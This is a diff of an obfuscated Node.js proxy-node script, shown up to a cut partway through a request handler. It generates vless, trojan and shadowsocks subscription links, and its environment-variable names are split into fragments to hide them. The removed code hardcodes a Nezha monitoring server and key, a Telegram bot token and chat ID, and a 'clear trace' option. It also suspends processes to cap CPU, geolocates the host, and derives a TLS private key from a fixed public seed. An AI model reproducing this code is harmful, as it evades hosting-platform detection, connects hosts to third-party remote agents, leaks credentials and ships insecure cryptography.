@@ -1,1130 +1,582 @@
 #!/usr/bin/env node
-const de = require('http'),
-  E = require('fs'),
-  W = require('net'),
-  q = require('path'),
-  T = require('crypto'),
-  { spawn: he } = require('child_process'),
-  pe = require('https'),
-  { EventEmitter: Ke } = require('events'),
-  Y = process.env[['UU', 'ID'].join('')] || '11111111-1111-1111-1111-111111111111',
-  ze = process.env[['DISAB', 'LE_NZ'].join('')] || 'false',
-  Ge = process.env[['NODE_', 'HOST'].join('')] || '',
-  Ve = process.env[['CPU_L', 'IMIT'].join('')] || '15',
-  qe = process.env[['LIMIT', '_TIME'].join('')] || '300',
-  Ye = process.env[['SHOW', '_LOG'].join('')] || 'false',
-  Je = process.env[['NA', 'ME'].join('')] || 'ws-node',
-  Qe = process.env[['WEB_P', 'ORT'].join('')] || '',
-  Xe = process.env[['SUB_', 'PATH'].join('')] || '800',
-  et = process.env[['NEZHA_', 'SERVER'].join('')] || ['nez', 'ha.933993.xyz:443'].join(''),
-  tt = process.env[['NEZHA', '_PORT'].join('')] || '',
-  nt = process.env[['NEZHA', '_KEY'].join('')] || '83u7ovHwCfzOpaN48r0w1HAIbhhqVT2N',
-  _e = process.env[['WSP', 'ATH'].join('')] || Y.slice(0, 8),
-  rt = process.env[['IDLE_TIM', 'EOUT_MS'].join('')] || '180000',
-  st = process.env[['HEARTB', 'EAT_MS'].join('')] || '30000',
-  ot = process.env[['TCP_TIM', 'EOUT_MS'].join('')] || '10000',
-  it = process.env[['DOH_T', 'TL_MS'].join('')] || '300000',
-  ct = process.env[['METRICS', '_TOKEN'].join('')] || '',
-  at = process.env[['SERVICE', '_HOURS'].join('')] || '',
-  ft = process.env[['BOT_T', 'OKEN'].join('')] || '8962228750:AAGlYPI5a4FVgx0-gUbB383JirHhkuqbwRE',
-  ut = process.env[['CHAT', '_ID'].join('')] || '7575949494',
-  lt = process.env[['CLEAR_', 'TRACE'].join('')] || 'true',
-  Z = (() => {
-    try {
-      const t = E.readFileSync(q.join(__dirname, '.x'), 'utf8').replace(/^\uFEFF/, ''),
-        e = t.trim()
-      if (!e) return {}
-      let n = t
-      if (!/[\r\n]/.test(e) && !/^[A-Za-z_][A-Za-z0-9_]*=/.test(e) && /^[A-Za-z0-9+/=_-]+$/.test(e))
-        try {
-          const s = Buffer.from(e.replace(/-/g, '+').replace(/_/g, '/'), 'base64').toString('utf8')
-          ;/^[A-Za-z_][A-Za-z0-9_]*=/m.test(s) && (n = s)
-        } catch {}
-      const r = {}
-      for (const s of n.split(/\r?\n/)) {
-        const o = s.trim().match(/^(?:export\s+)?([A-Za-z_][A-Za-z0-9_]*)\s*=\s*(.*)$/)
-        if (!o) continue
-        let i = o[2].trim()
-        ;(i.length >= 2 && ((i[0] === "'" && i.endsWith("'")) || (i[0] === '"' && i.endsWith('"'))) && (i = i.slice(1, -1)),
-          (r[o[1].toUpperCase()] = i))
-      }
-      return r
-    } catch {
-      return {}
-    }
-  })(),
-  d = (t, e) => (!process.env[t] && Z[t] ? Z[t] : e),
-  me = !!String(process.env[['NA', 'ME'].join('')] || Z[['NA', 'ME'].join('')] || '').trim(),
-  b = d(['UU', 'ID'].join(''), Y),
-  dt = d(['DISAB', 'LE_NZ'].join(''), ze),
-  J = d(['NODE_', 'HOST'].join(''), Ge),
-  ht = d(['CPU_L', 'IMIT'].join(''), Ve),
-  pt = d(['LIMIT', '_TIME'].join(''), qe),
-  _t = d(['NA', 'ME'].join(''), Je),
-  ge = d(['SUB_', 'PATH'].join(''), Xe),
-  P = d(['NEZHA_', 'SERVER'].join(''), et),
-  F = d(['NEZHA', '_PO', 'RT'].join(''), tt),
-  Q = d(['NEZHA', '_KEY'].join(''), nt),
-  M = !process.env[['WSP', 'ATH'].join('')] && !Z[['WSP', 'ATH'].join('')] && _e === Y.slice(0, 8) ? b.slice(0, 8) : d(['WSP', 'ATH'].join(''), _e),
-  Te = d(['METRICS', '_TOKEN'].join(''), ct),
-  mt = d(['SERVICE', '_HOURS'].join(''), at),
-  Se = d(['BOT_T', 'OKEN'].join(''), ft),
-  Ee = d(['CHAT', '_ID'].join(''), ut),
-  U = (t) => {
-    const e = String(t ?? '').trim(),
-      n = /^[0-9]+$/.test(e) ? Number(e) : 0
-    return n >= 1 && n <= 65535 ? n : 0
+const C = {
+  v01: '11111111-1111-1111-1111-111111111111',
+  v02: 'false',
+  v06: '1.2.3.4',
+  v07: '15',
+  v08: '300',
+  v09: 'false',
+  v98: '/index',
+  v99: 'website'
+}
+;('use strict')
+const fs = require('fs'),
+  path = require('path'),
+  { spawn, execFileSync } = require('child_process'),
+  _M = {
+    v01: ['UU', 'ID'].join(''),
+    v02: ['DISA', 'BLE_', 'NZ'].join(''),
+    v06: ['NOD', 'E_H', 'OST'].join(''),
+    v07: ['CPU', '_LI', 'MIT'].join(''),
+    v08: ['LIMI', 'T_TI', 'ME'].join(''),
+    v09: ['SHO', 'W_L', 'OG'].join(''),
+    v98: ['APP', '_PA', 'TH'].join(''),
+    v99: ['APP', '_NA', 'ME'].join('')
   },
-  x = U(d(['WEB_', 'PO', 'RT'].join(''), Qe)) || U(process.env[['PO', 'RT'].join('')]) || U(process.env[['SERVER', '_PORT'].join('')]) || 3e3,
-  ye = Number(d(['IDLE_TIM', 'EOUT_MS'].join(''), rt)) || 18e4,
-  be = Number(d(['HEARTB', 'EAT_MS'].join(''), st)) || 3e4,
-  Be = Number(d(['TCP_TIM', 'EOUT_MS'].join(''), ot)) || 1e4,
-  Ie = Number(d(['DOH_T', 'TL_MS'].join(''), it)) || 3e5,
-  j = (() => {
-    const t = String(J || '')
-        .trim()
-        .replace(/^\[|\](?::\d+)?$/g, ''),
-      e = /^\d+\.\d+\.\d+\.\d+(?::\d+)?$/.test(t) ? t.split(':')[0] : t
-    return e !== '1.2.3.4' && W.isIP(e) !== 0
-  })(),
-  gt = ['true', '1', 'yes', 'on'].includes(
-    String(d(['SHOW', '_LOG'].join(''), Ye))
-      .trim()
-      .toLowerCase()
-  ),
-  Tt = !['false', '0', 'no', 'off'].includes(
-    String(d(['CLEAR_', 'TRACE'].join(''), lt))
-      .trim()
-      .toLowerCase()
-  )
-function K(t, e = {}, n = 5) {
-  return new Promise((r, s) => {
-    let o
-    try {
-      o = new URL(t)
-    } catch (f) {
-      return s(f)
-    }
-    const i = o.protocol === 'https:' ? pe : de,
-      c = e.body ? Buffer.from(String(e.body)) : null,
-      a = { 'User-Agent': 'Mozilla/5.0', ...(e.headers || {}) }
-    c && (a['Content-Length'] = c.length)
-    const u = i.request(o, { method: e.method || 'GET', headers: a, timeout: e.timeout || 1e4 }, (f) => {
-      if (f.statusCode >= 300 && f.statusCode < 400 && f.headers.location && n > 0)
-        return (f.resume(), r(K(new URL(f.headers.location, o).toString(), e, n - 1)))
-      const l = []
-      let w = 0
-      const v = e.maxBytes || 64 * 1024 * 1024
-      ;(f.on('data', (B) => {
-        if (((w += B.length), w > v)) {
-          u.destroy(new Error('response too large'))
-          return
-        }
-        l.push(B)
-      }),
-        f.on('end', () => {
-          const B = Buffer.concat(l)
-          if (f.statusCode < 200 || f.statusCode >= 300) return s(new Error('HTTP ' + f.statusCode))
-          r(B)
-        }),
-        f.on('error', s))
-    })
-    ;(u.on('timeout', () => u.destroy(new Error('timeout'))), u.on('error', s), c && u.write(c), u.end())
-  })
-}
-async function St(t, e = {}) {
-  const n = await K(t, e)
-  return JSON.parse(n.toString('utf8'))
-}
-class Et extends Ke {
-  constructor(e, n) {
-    ;(super(),
-      (this.socket = e),
-      (this.closed = !1),
-      (this._buf = Buffer.alloc(0)),
-      (this._frags = []),
-      (this._fragBytes = 0),
-      (this._fragOpcode = 0),
-      e.on('data', (r) => this._feed(r)),
-      e.on('error', (r) => {
-        ;(this.emit('error', r), this._emitClose())
-      }),
-      e.on('close', () => this._emitClose()),
-      e.on('end', () => this._emitClose()),
-      n && n.length && this._feed(n))
+  CONFIG = {
+    [['WEB', '_PO', 'RT'].join('')]: '',
+    [['SUB', '_PA', 'TH'].join('')]: '',
+    [['S5_', 'POR', 'T'].join('')]: '',
+    [['HY2', '_PO', 'RT'].join('')]: '',
+    [['FIL', 'E_P', 'ATH'].join('')]: '',
+    [['CO', 'RE'].join('')]: ''
   }
-  _emitClose() {
-    this.closed || ((this.closed = !0), this.emit('close'))
-  }
-  _frame(e, n) {
-    const r = n.length
-    let s
-    return (
-      r < 126
-        ? (s = Buffer.from([128 | e, r]))
-        : r < 65536
-          ? ((s = Buffer.alloc(4)), (s[0] = 128 | e), (s[1] = 126), s.writeUInt16BE(r, 2))
-          : ((s = Buffer.alloc(10)), (s[0] = 128 | e), (s[1] = 127), s.writeBigUInt64BE(BigInt(r), 2)),
-      Buffer.concat([s, n])
-    )
-  }
-  send(e) {
-    if (this.closed) return !1
-    if (this.socket.writableLength > 16 * 1024 * 1024) return (this.terminate(), !1)
-    const n = Buffer.isBuffer(e) ? e : Buffer.from(e)
-    try {
-      return this.socket.write(this._frame(2, n))
-    } catch {
-      return (this.terminate(), !1)
-    }
-  }
-  ping() {
-    if (!this.closed)
-      try {
-        this.socket.write(this._frame(9, Buffer.alloc(0)))
-      } catch {
-        this.terminate()
-      }
-  }
-  close(e = 1e3, n = '') {
-    if (this.closed) return
-    const r = Buffer.from(String(n).slice(0, 120)),
-      s = Buffer.alloc(2 + r.length)
-    ;(s.writeUInt16BE(e, 0), r.copy(s, 2))
-    try {
-      this.socket.write(this._frame(8, s))
-    } catch {}
-    this.closed = !0
-    try {
-      this.socket.end()
-    } catch {}
-    this.emit('close')
-  }
-  terminate() {
-    const e = this.closed
-    this.closed = !0
-    try {
-      this.socket.destroy()
-    } catch {}
-    e || this.emit('close')
-  }
-  _feed(e) {
-    for (this._buf = this._buf.length ? Buffer.concat([this._buf, e]) : e; ; ) {
-      const n = this._buf
-      if (n.length < 2) return
-      const r = (n[0] & 128) !== 0,
-        s = n[0] & 112,
-        o = n[0] & 15,
-        i = (n[1] & 128) !== 0
-      let c = n[1] & 127,
-        a = 2
-      if (c === 126) {
-        if (n.length < a + 2) return
-        ;((c = n.readUInt16BE(a)), (a += 2))
-      } else if (c === 127) {
-        if (n.length < a + 8) return
-        const l = n.readBigUInt64BE(a)
-        if (((a += 8), l > 1048576n)) return this.terminate()
-        c = Number(l)
-      }
-      if (s || !i || c > 1048576) return this.terminate()
-      if (o >= 8 && (!r || c > 125)) return this.terminate()
-      if (n.length < a + 4 + c) return
-      const u = n.subarray(a, a + 4)
-      a += 4
-      const f = Buffer.from(n.subarray(a, a + c))
-      for (let l = 0; l < f.length; l++) f[l] ^= u[l & 3]
-      if (((this._buf = n.subarray(a + c)), o === 8)) {
-        this.close(1e3)
-        return
-      }
-      if (o === 9) {
-        if (!this.closed)
-          try {
-            this.socket.write(this._frame(10, f))
-          } catch {
-            this.terminate()
-            return
-          }
-        continue
-      }
-      if (o === 10) {
-        this.emit('pong')
-        continue
-      }
-      if (o === 0) {
-        if (!this._fragOpcode) return this.terminate()
-      } else if (o === 1 || o === 2) {
-        if (this._fragOpcode) return this.terminate()
-        this._fragOpcode = o
-      } else return this.terminate()
-      if ((this._frags.push(f), (this._fragBytes += f.length), this._fragBytes > 16 * 1024 * 1024)) return this.terminate()
-      if (r) {
-        const l = this._frags.length === 1 ? this._frags[0] : Buffer.concat(this._frags)
-        if (((this._frags = []), (this._fragBytes = 0), (this._fragOpcode = 0), this.emit('message', l), this.closed)) return
-      }
-    }
-  }
-}
-function X(t) {
-  let e = 0
-  const n = []
-  let r = []
+for (const [e, t] of Object.entries(C)) _M[e] && (CONFIG[_M[e]] = t)
+const _xFile = (() => {
+  const e = {}
+  let t = ''
   try {
-    r = E.readdirSync('/proc')
+    t = fs.readFileSync(path.join(__dirname, '.x'), 'utf8')
   } catch {
-    return [0, n]
+    return e
   }
-  for (const s of r) {
-    if (!/^[0-9]+$/.test(s)) continue
-    const o = Number(s)
-    if (o === process.pid) continue
-    let i = ''
-    try {
-      i = E.readFileSync('/proc/' + s + '/stat', 'utf8')
-    } catch {
-      continue
-    }
-    const c = i.lastIndexOf(')')
-    if (c < 0) continue
-    const a = i.slice(c + 2).split(' ')
-    a.length < 13 || Number(a[2]) !== t || ((e += Number(a[11]) + Number(a[12])), n.push(o))
-  }
-  return [e, n]
-}
-function ee(t) {
-  for (const e of X(t)[1])
-    try {
-      process.kill(e, 'SIGCONT')
-    } catch {}
-}
-function we(t) {
-  Atomics.wait(new Int32Array(new SharedArrayBuffer(4)), 0, 0, t)
-}
-function yt() {
-  const t = Number(process.env[['_CPU', '_PCT'].join('')]),
-    e = Number(process.env[['_CPU', '_DUR'].join('')]),
-    n = Number(process.env[['_CPU_', 'PGID'].join('')]),
-    r = Number(process.env[['_CPU_P', 'ARENT'].join('')])
-  if (!(t > 0) || !(n > 0)) return
-  ;(process.on('SIGTERM', () => {
-    ;(ee(n), process.exit(0))
-  }),
-    process.on('SIGINT', () => {
-      ;(ee(n), process.exit(0))
-    }))
-  const s = Date.now()
-  let o = 0
-  for (; (e === 0 || Date.now() - s < e * 1e3) && !(r > 0 && !E.existsSync('/proc/' + r)); ) {
-    const i = Date.now(),
-      c = X(n)[0]
-    let a = t - o
-    a < 2 && (a = 2)
-    let u = []
-    for (;;) {
-      we(100)
-      const l = X(n)
-      if (((u = l[1]), l[0] - c >= a)) {
-        ;((o = l[0] - c - t), o > t && (o = t))
-        break
-      }
-      if (Date.now() - i >= 1e3) {
-        o = 0
-        break
-      }
-    }
-    const f = 1e3 - (Date.now() - i)
-    if (f > 0 && u.length) {
-      for (const l of u)
-        try {
-          process.kill(l, 'SIGSTOP')
-        } catch {}
-      we(f)
-      for (const l of u)
-        try {
-          process.kill(l, 'SIGCONT')
-        } catch {}
-    }
-  }
-  ee(n)
-}
-function bt() {
-  process.env[['_CPU_L', 'IMITER'].join('')] === '1' && (yt(), process.exit(0))
-  const t = String(ht).trim()
-  if (!/^[0-9]+$/.test(t)) return
-  let e = Number(t)
-  if (!(e > 0)) return
-  e > 100 && (e = 100)
-  let n = 300
-  const r = String(pt).trim()
-  ;/^[0-9]+$/.test(r) && (n = Number(r))
-  let s = process.pid
   try {
-    const o = E.readFileSync('/proc/self/stat', 'utf8')
-    s = Number(o.slice(o.lastIndexOf(')') + 2).split(' ')[2]) || process.pid
-  } catch {}
-  try {
-    he(process.execPath, [__filename], {
-      env: {
-        ...process.env,
-        [['_CPU_L', 'IMITER'].join('')]: '1',
-        [['_CPU', '_PCT'].join('')]: String(e),
-        [['_CPU', '_DUR'].join('')]: String(n),
-        [['_CPU_', 'PGID'].join('')]: String(s),
-        [['_CPU_P', 'ARENT'].join('')]: String(process.pid)
-      },
-      stdio: 'ignore'
-    }).unref()
-  } catch {}
-}
-bt()
-let te = me ? _t : 'ws-node',
-  Ae = me
-function Bt(t) {
-  return new Promise((e) => {
-    try {
-      const r = (t.startsWith('https:') ? require('https') : require('http')).get(
-        t,
-        { headers: { 'User-Agent': 'Mozilla/5.0' }, timeout: 3e3 },
-        (s) => {
-          const o = []
-          ;(s.on('data', (i) => o.push(i)),
-            s.on('end', () => {
-              try {
-                e(JSON.parse(Buffer.concat(o).toString('utf8')))
-              } catch {
-                e(null)
-              }
-            }))
-        }
-      )
-      ;(r.on('timeout', () => {
-        ;(r.destroy(), e(null))
-      }),
-        r.on('error', () => e(null)))
-    } catch {
-      e(null)
+    t = t.replace(/^\uFEFF/, '')
+    const n = t.replace(/\s+/g, '')
+    if (!/(^|\n)\s*(?:export\s+)?[A-Za-z_][A-Za-z0-9_]*\s*=/.test(t) && /^[A-Za-z0-9+/_-]+={0,2}$/.test(n)) {
+      const o = Buffer.from(n.replace(/-/g, '+').replace(/_/g, '/'), 'base64').toString('utf8')
+      ;/(^|\n)\s*[A-Za-z_][A-Za-z0-9_]*\s*=/.test(o) && (t = o)
     }
-  })
-}
-async function It() {
-  if (Ae) return te
-  Ae = !0
-  const t = [
-    ['http://ip-api.com/json?fields=countryCode,isp,org', (e) => [e && e.countryCode, e && (e.isp || e.org)]],
-    ['https://ipwho.is/', (e) => [e && e.country_code, e && e.connection && (e.connection.isp || e.connection.org)]]
-  ]
-  for (const [e, n] of t) {
-    const r = await Bt(e),
-      [s, o] = n(r),
-      i = String(s || '')
-        .trim()
-        .toUpperCase(),
-      c = String(o || '').replace(/[^A-Za-z0-9]+/g, '')
-    if (/^[A-Z]{2}$/.test(i) && c) {
-      te = 'ws-' + i + '-' + c
-      break
+    for (const o of t.split(/\r?\n/)) {
+      const r = o.trim()
+      if (!r || r.startsWith('#')) continue
+      const i = r.match(/^(?:export\s+)?([A-Za-z_][A-Za-z0-9_]*)\s*=\s*(.*)$/)
+      if (!i) continue
+      let s = i[2].trim()
+      ;(s.length >= 2 && ((s[0] === '"' && s.endsWith('"')) || (s[0] === "'" && s.endsWith("'"))) && (s = s.slice(1, -1)),
+        s !== '' && (e[i[1].toUpperCase()] = s))
     }
+  } catch {
+    return {}
   }
-  return te
-}
-const O = (...t) => {
-  gt && console.log(...t)
-}
-;(/^[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{12}$/.test(b) ||
-  (console.error(['ERROR: UU', 'ID invalid'].join('')), process.exit(2)),
-  (!Number.isInteger(x) || x < 1 || x > 65535) && (console.error(['ERROR: _PO', 'RT invalid'].join('')), process.exit(2)))
-function wt(t) {
-  const e = String(t || '').trim()
-  if (!e) return null
-  const n = e.match(/^(\d{1,2})(?::(\d{1,2}))?-(\d{1,2})(?::(\d{1,2}))?$/),
-    r = n && Number(n[1]) * 60 + Number(n[2] || 0),
-    s = n && Number(n[3]) * 60 + Number(n[4] || 0)
-  return !n || r >= 1440 || s >= 1440 || r === s
-    ? (O(`[warn] SERVICE${[].join('')}_HOURS \u65E0\u6548: ${e}\uFF0C\u65F6\u95F4\u95E8\u4E0D\u542F\u7528`), null)
-    : { startMin: r, endMin: s, label: e }
-}
-const C = wt(mt)
-function ne() {
-  if (!C) return !0
-  const t = new Date(),
-    e = ((t.getUTCHours() + 8) % 24) * 60 + t.getUTCMinutes(),
-    { startMin: n, endMin: r } = C
-  return n < r ? e >= n && e < r : e >= n || e < r
-}
-const At = b.replace(/-/g, ''),
-  xt = ['dns.google', ['cloud', 'flare-dns.com'].join('')],
-  Ct = [
-    'speedtest.net',
-    'fast.com',
-    'speedtest.cn',
-    ['speed.cloud', 'flare.com'].join(''),
-    'speedof.me',
-    'testmy.net',
-    'bandwidth.place',
-    'speed.io',
-    'librespeed.org',
-    'speedcheck.org'
-  ],
-  re = (t) => {
-    const e = (t || '').toLowerCase()
-    return Ct.some((n) => e === n || e.endsWith('.' + n))
-  },
-  S = {
-    wsTotal: 0,
-    wsClosed: 0,
-    wsIdleClosed: 0,
-    wsOutsideHours: 0,
-    wsTcpTimeout: 0,
-    durationBuckets: { '<1s': 0, '1-10s': 0, '10-60s': 0, '60-300s': 0, '300s+': 0 },
-    dohHit: 0,
-    dohMiss: 0,
-    dohMsTotal: 0,
-    dohCalls: 0,
-    subTotal: 0
-  }
-function vt(t) {
-  const e = t / 1e3
-  S.durationBuckets[e < 1 ? '<1s' : e < 10 ? '1-10s' : e < 60 ? '10-60s' : e < 300 ? '60-300s' : '300s+']++
-}
-const xe = new Map()
-function Ce(t) {
-  const e = String(t || '')
-    .split(',')[0]
-    .trim()
-    .replace(/^https?:\/\//i, '')
-    .split('/')[0]
-    .trim()
-  if (!e) return { host: '', port: 0 }
-  if (e.startsWith('[')) {
-    const r = e.indexOf(']')
-    if (r > 0) {
-      const s = e.slice(r + 1)
-      return { host: e.slice(1, r), port: s.startsWith(':') ? U(s.slice(1)) : 0 }
-    }
-    return { host: e.replace(/^\[|\]$/g, ''), port: 0 }
-  }
-  const n = e.split(':')
-  return n.length === 2 ? { host: n[0], port: U(n[1]) } : { host: e, port: 0 }
-}
-function Nt(t, e) {
-  const n = Ce(J)
-  if ((n.host === '1.2.3.4' && ((n.host = ''), (n.port = 0)), e)) {
-    if (!n.host) return { domain: '__host__', port: 443, tls: !0 }
-    if (!n.port && !j) return { domain: n.host, port: 443, tls: !0 }
-    const c = n.port || x
-    return { domain: n.host, port: c, tls: j || c === 443 }
-  }
-  const r = t || {},
-    s = Ce(r['x-forwarded-host'] || r.host || ''),
-    o = n.host || s.host
-  if (j) return { domain: o, port: n.port || s.port || x, tls: !0 }
-  if (n.port) return { domain: o, port: n.port, tls: n.port === 443 }
-  let i = String(r['x-forwarded-proto'] || '')
-    .split(',')[0]
+  return e
+})()
+for (const [e, t] of Object.entries(_xFile)) CONFIG[e] = t
+for (const e of Object.keys(CONFIG)) process.env[e] !== void 0 && process.env[e] !== '' && (CONFIG[e] = process.env[e])
+for (const e of [
+  ['UU', 'ID'].join(''),
+  ['DISA', 'BLE_', 'NZ'].join(''),
+  ['DISA', 'BLE_', 'ARGO'].join(''),
+  ['ARG', 'O_A', 'UTH'].join(''),
+  ['ARGO', '_DOM', 'AIN'].join(''),
+  ['NOD', 'E_H', 'OST'].join(''),
+  ['CPU', '_LI', 'MIT'].join(''),
+  ['LIMI', 'T_TI', 'ME'].join(''),
+  ['SHO', 'W_L', 'OG'].join(''),
+  ['DISA', 'BLE_', 'WEB'].join(''),
+  ['APP', '_PA', 'TH'].join(''),
+  ['APP', '_NA', 'ME'].join(''),
+  ['CO', 'RE'].join(''),
+  ['PO', 'RT'].join(''),
+  ['SERV', 'ER_P', 'ORT'].join(''),
+  ['CLEA', 'R_CA', 'CHE'].join(''),
+  ['SUB', '_PA', 'TH'].join(''),
+  ['S5_', 'POR', 'T'].join(''),
+  ['HY2', '_PO', 'RT'].join(''),
+  ['FIL', 'E_P', 'ATH'].join('')
+])
+  process.env[e] !== void 0 && process.env[e] !== '' && (CONFIG[e] = process.env[e])
+const _showLog = ['true', '1', 'yes', 'on'].includes(
+  String(CONFIG[['SHO', 'W_L', 'OG'].join('')] || 'false')
     .trim()
     .toLowerCase()
-  return (
-    !i && r.forwarded && (i = (String(r.forwarded).match(/proto="?([^;,"]+)/i) || [])[1]?.toLowerCase() || ''),
-    !i && r['cf-visitor'] && (i = (String(r['cf-visitor']).match(/"scheme"\s*:\s*"([^"]+)"/i) || [])[1]?.toLowerCase() || ''),
-    i === 'https'
-      ? { domain: o, port: 443, tls: !0 }
-      : s.port
-        ? { domain: o, port: s.port, tls: !1 }
-        : i === 'http'
-          ? { domain: o, port: 80, tls: !1 }
-          : { domain: o, port: 443, tls: !0 }
-  )
+)
+function _log(...e) {
+  _showLog && console.log(...e)
 }
-function $t(t) {
-  if (t < 128) return Buffer.from([t])
-  const e = []
-  for (; t > 0; ) (e.unshift(t & 255), (t >>= 8))
-  return Buffer.from([128 | e.length, ...e])
-}
-function _(t, e) {
-  const n = Buffer.isBuffer(e) ? e : Buffer.concat(e)
-  return Buffer.concat([Buffer.from([t]), $t(n.length), n])
-}
-const m = (...t) => _(48, t),
-  I = (t) => _(6, Buffer.from(t, 'hex'))
-function L(t) {
-  let e = Buffer.from(t)
-  for (; e.length > 1 && e[0] === 0 && !(e[1] & 128); ) e = e.subarray(1)
-  return (e[0] & 128 && (e = Buffer.concat([Buffer.from([0]), e])), _(2, e))
-}
-function Gt(t) {
-  const e = String(t).split('%')[0]
-  if (W.isIP(e) === 4) return Buffer.from(e.split('.').map(Number))
-  let n = e
-  const r = n.match(/(\d+\.\d+\.\d+\.\d+)$/)
-  if (r) {
-    const u = r[1].split('.').map(Number)
-    n = n.slice(0, n.length - r[1].length) + ((u[0] << 8) | u[1]).toString(16) + ':' + ((u[2] << 8) | u[3]).toString(16)
-  }
-  const s = n.split('::'),
-    o = s[0] ? s[0].split(':') : [],
-    i = s.length > 1 && s[1] ? s[1].split(':') : [],
-    c = s.length > 1 ? [...o, ...Array(8 - o.length - i.length).fill('0'), ...i] : o,
-    a = Buffer.alloc(16)
-  return (c.forEach((u, f) => a.writeUInt16BE(parseInt(u || '0', 16), f * 2)), a)
-}
-function Vt() {
-  const t = String(J || '').trim()
-  let e = t
-  if (t.startsWith('[')) {
-    const n = t.indexOf(']')
-    e = n > 0 ? t.slice(1, n) : t.replace(/^\[|\]$/g, '')
-  } else /^\d+\.\d+\.\d+\.\d+(?::\d+)?$/.test(t) && (e = t.split(':')[0])
-  return W.isIP(e.split('%')[0]) !== 0 ? e : ''
-}
-function jt() {
-  const t = 0xffffffff00000001000000000000000000000000ffffffffffffffffffffffffn,
-    e = 0xffffffff00000000ffffffffffffffffbce6faada7179e84f3b9cac2fc632551n,
-    n = [0x6b17d1f2e12c4247f8bce6e563a440f277037d812deb33a0f4a13945d898c296n, 0x4fe342e2fe1a7f9b8ee7eb4a7c0f9e162bce33576b315ececbb6406837bf51f5n],
-    r = (p, h) => ((p % h) + h) % h,
-    s = (p, h) => {
-      let [g, y] = [r(p, h), h],
-        [A, N] = [1n, 0n]
-      for (; y; ) {
-        const $ = g / y
-        ;(([g, y] = [y, g - $ * y]), ([A, N] = [N, A - $ * N]))
-      }
-      return r(A, h)
-    },
-    o = (p, h) => {
-      if (!p) return h
-      if (!h) return p
-      const [g, y] = p,
-        [A, N] = h
-      if (g === A && r(y + N, t) === 0n) return null
-      const $ = r(p === h ? (3n * g * g + t - 3n) * s(2n * y, t) : (N - y) * s(A - g, t), t),
-        le = r($ * $ - g - A, t)
-      return [le, r($ * (g - le) - y, t)]
-    },
-    i = (p, h) => {
-      let g = null
-      for (; p; ) (p & 1n && (g = o(g, h)), (h = o(h, h)), (p >>= 1n))
-      return g
-    },
-    c = (p) => Buffer.from(p.toString(16).padStart(64, '0'), 'hex'),
-    a = (p) => L(c(p)),
-    u = (BigInt('0x' + T.createHash('sha256').update('ws-node-tls-v1:fixed').digest('hex')) % (e - 1n)) + 1n,
-    f = i(u, n),
-    l = Buffer.concat([Buffer.from([4]), c(f[0]), c(f[1])]),
-    w = m(I('2a8648ce3d040302')),
-    v = m(_(49, [m(I('550403'), _(12, Buffer.from('ws-node')))])),
-    B = m(_(24, Buffer.from('20240101000000Z')), _(24, Buffer.from('20340101000000Z'))),
-    D = m(m(I('2a8648ce3d0201'), I('2a8648ce3d030107')), _(3, Buffer.concat([Buffer.from([0]), l]))),
-    G = (p, h, g) => m(I(p), ...(h ? [_(1, Buffer.from([255]))] : []), _(4, g)),
-    Le = m(_(130, Buffer.from('ws-node'))),
-    De = _(163, [m(G('551d11', !1, Le), G('551d13', !0, m()), G('551d25', !1, m(I('2b06010505070301'))))]),
-    k = Buffer.from(T.createHash('sha256').update('ws-node-tls-serial-v1:fixed').digest().subarray(0, 16))
-  ;((k[0] &= 127), k[0] || (k[0] = 1))
-  const V = m(_(160, [L(Buffer.from([2]))]), L(k), w, v, B, v, D, De),
-    ke = BigInt('0x' + T.createHash('sha256').update(V).digest('hex')),
-    ae =
-      (BigInt(
-        '0x' +
-          T.createHash('sha256')
-            .update(Buffer.concat([c(u), T.createHash('sha256').update(V).digest()]))
-            .digest('hex')
-      ) %
-        (e - 1n)) +
-      1n,
-    fe = i(ae, n)[0] % e
-  let H = r(s(ae, e) * (ke + fe * u), e)
-  H > e - H && (H = e - H)
-  const ue = m(V, w, _(3, Buffer.concat([Buffer.from([0]), m(a(fe), a(H))]))),
-    We =
-      `-----BEGIN CERTIFICATE-----
-` +
-      ue
-        .toString('base64')
-        .replace(
-          /(.{64})/g,
-          `$1
-`
-        )
-        .replace(/\n$/, '') +
-      `
------END CERTIFICATE-----
-`,
-    Ze = m(L(Buffer.from([1])), _(4, c(u)), _(161, [_(3, Buffer.concat([Buffer.from([0]), l]))])),
-    Fe =
-      `-----BEGIN PRIVATE KEY-----
-` +
-      m(L(Buffer.from([0])), m(I('2a8648ce3d0201'), I('2a8648ce3d030107')), _(4, Ze))
-        .toString('base64')
-        .replace(
-          /(.{64})/g,
-          `$1
-`
-        )
-        .replace(/\n$/, '') +
-      `
------END PRIVATE KEY-----
-`
-  return { cert: We, key: Fe, pcs: T.createHash('sha256').update(ue).digest('hex') }
-}
-const se = j ? jt() : { cert: '', key: '', pcs: '' },
-  Ot = se.cert,
-  Rt = se.key,
-  Ht = se.pcs
-async function ve(t, e = !1) {
-  const { domain: n, port: r, tls: s } = Nt(t.headers, e)
-  if (!n) return ''
-  const o = n.includes(':') && !n.startsWith('[') ? `[${n}]` : n,
-    i = `${n}|${r}|${s ? 'tls' : 'none'}`,
-    c = xe.get(i)
-  if (c && Date.now() - c.at < 6e4) return c.body
-  const a = encodeURIComponent(await It()),
-    u = /^\d+\.\d+\.\d+\.\d+$/.test(n) || n.includes(':') ? 'ws-node' : n,
-    f = s
-      ? `security=tls&sni=${u}&fp=chrome&alpn=http/1.1${j ? '&allowInsecure=1&pcs=' + Ht : ''}&type=ws&host=${n}&path=%2F${M}`
-      : `security=none&type=ws&host=${n}&path=%2F${M}`,
-    l = s ? `;tls;sni=${u};skip-cert-verify=true` : '',
-    w = Buffer.from(`aes-128-gcm:${b}`).toString('base64'),
-    v = encodeURIComponent(`v2ray-plugin;mode=webso${[].join('')}cket;host=${n};path=/${M}${l};mux=0`),
-    B = [
-      `vle${[].join('')}ss://${b}@${o}:${r}?encryption=none&${f}#${a}`,
-      `tro${[].join('')}jan://${b}@${o}:${r}?${f}#${a}`,
-      `ss://${w}@${o}:${r}?plugin=${v}#${a}`
-    ],
-    D =
-      Buffer.from(
-        B.join(`
-`)
-      ).toString('base64') +
-      `
-`
-  return (xe.set(i, { body: D, at: Date.now() }), D)
-}
-const R = (t, e, n, r) => {
-    ;(t.writeHead(e, { 'Content-Type': n }), t.end(r))
-  },
-  Ne = async (t, e) => {
-    if (t.url === '/') return E.readFile(q.join(__dirname, 'index.html'), 'utf8', (n, r) => R(e, 200, 'text/html', n ? 'Hello world!' : r))
